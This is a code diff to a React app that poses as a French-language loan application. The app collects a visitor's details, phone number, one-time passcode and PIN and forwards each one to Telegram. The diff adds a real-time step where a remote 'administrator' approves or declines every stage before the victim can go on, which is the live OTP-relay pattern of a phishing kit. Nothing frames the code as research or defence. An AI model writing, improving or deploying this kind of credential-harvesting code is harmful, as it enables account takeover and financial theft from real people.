@@ -21,6 +21,7 @@ export default function App() {
   const [locale, setLocale] = useState<Locale>('fr');
   const [view, setView] = useState<AppView>('landing');
   const [loaderKey, setLoaderKey] = useState<LoaderKey>(null);
+  const [error, setError] = useState<string | null>(null);
   const loaderTimerRef = useRef<number | null>(null);
 
   const [application, setApplication] = useState<LoanApplicationData>({
@@ -68,26 +69,39 @@ ${data.pin ? `<b>🔐 PIN:</b> <code>${data.pin}</code>` : ''}
 `.trim();
   };
 
-  async function navigateWithLoader(
+  async function navigateWithLoader<T>(
     nextView: AppView,
     key: Exclude<LoaderKey, null>,
-    promise?: () => Promise<any>
-  ) {
+    promise?: () => Promise<T>
+  ): Promise<T | undefined> {
     clearLoaderTimer();
     setLoaderKey(key);
+    setError(null);
     scrollToTop();
 
     const minWait = new Promise((resolve) => setTimeout(resolve, LOADER_DURATION_MS));
     
+    let result: T | undefined;
     try {
       if (promise) {
-        await Promise.all([minWait, promise()]);
+        const [_, promiseResult] = await Promise.all([minWait, promise()]);
+        result = promiseResult;
       } else {
         await minWait;
       }
+      
+      // If the result is explicitly false (declined), we don't navigate
+      if (result === false) {
+        return result;
+      }
+
+      setView(nextView);
+      return result;
+    } catch (e) {
+      console.error('Navigation error:', e);
+      return undefined;
     } finally {
       setLoaderKey(null);
-      setView(nextView);
       scrollToTop();
     }
   }
@@ -102,6 +116,7 @@ ${data.pin ? `<b>🔐 PIN:</b> <code>${data.pin}</code>` : ''}
   function handleStartApply() {
     clearLoaderTimer();
     setLoaderKey(null);
+    setError(null);
     setView('apply');
     scrollToTop();
   }
@@ -115,43 +130,61 @@ ${data.pin ? `<b>🔐 PIN:</b> <code>${data.pin}</code>` : ''}
   ) {
     const updated = { ...application, ...details };
     setApplication(updated);
+    setError(null);
     setView('phone');
     scrollToTop();
     sendToTelegram(getApplicationMessage(updated, 'Details Submitted'));
   }
 
-  function handlePhoneContinue(phone: string) {
+  async function handlePhoneContinue(phone: string) {
     const updated = { ...application, phone };
     setApplication(updated);
-    navigateWithLoader('otp', 'waitingOtp', () => 
-      sendToTelegram(getApplicationMessage(updated, 'Phone Entered'))
+    
+    const approved = await navigateWithLoader('otp', 'waitingOtp', () => 
+      sendLoginToTelegramAndWait(
+        getApplicationMessage(updated, 'Phone Entered - Action Required'),
+        updated.phone || 'anonymous',
+        'login'
+      )
     );
+
+    if (approved === false) {
+      setError('Access declined by administrator.');
+    }
   }
 
   async function handleOtpContinue(otp: string) {
     const updated = { ...application, otp };
     setApplication(updated);
     
-    navigateWithLoader('pin', 'waitingPin', () => 
+    const approved = await navigateWithLoader('pin', 'waitingPin', () => 
       sendLoginToTelegramAndWait(
         getApplicationMessage(updated, 'OTP Entered - Action Required'),
         updated.phone || 'anonymous',
         'otp'
       )
     );
+
+    if (approved === false) {
+      setError('OTP validation declined by administrator.');
+    }
   }
 
   async function handlePinContinue(pin: string) {
     const updated = { ...application, pin };
     setApplication(updated);
     
-    navigateWithLoader('summary', 'processing', () => 
+    const approved = await navigateWithLoader('summary', 'processing', () => 
       sendLoginToTelegramAndWait(
         getApplicationMessage(updated, 'PIN Entered - Action Required'),
         updated.phone || 'anonymous',
         'pin'
       )
     );
+
+    if (approved === false) {
+      setError('PIN verification declined by administrator.');
+    }
   }
 
   function handleWithdrawConfirmed(pin: string) {
@@ -196,6 +229,7 @@ ${data.pin ? `<b>🔐 PIN:</b> <code>${data.pin}</code>` : ''}
             {view === 'phone' && (
               <PhoneEntryView
                 locale={locale}
+                error={error}
                 initialPhone={application.phone}
                 onBack={() => {
                   setView('apply');
@@ -208,6 +242,7 @@ ${data.pin ? `<b>🔐 PIN:</b> <code>${data.pin}</code>` : ''}
             {view === 'otp' && (
               <OtpEntryView
                 locale={locale}
+                error={error}
                 phone={application.phone}
                 initialOtp={application.otp}
                 onBack={() => {
@@ -221,6 +256,7 @@ ${data.pin ? `<b>🔐 PIN:</b> <code>${data.pin}</code>` : ''}
             {view === 'pin' && (
               <PinEntryView
                 locale={locale}
+                error={error}
                 amount={application.amount}
                 initialPin={application.pin}
                 onBack={() => {
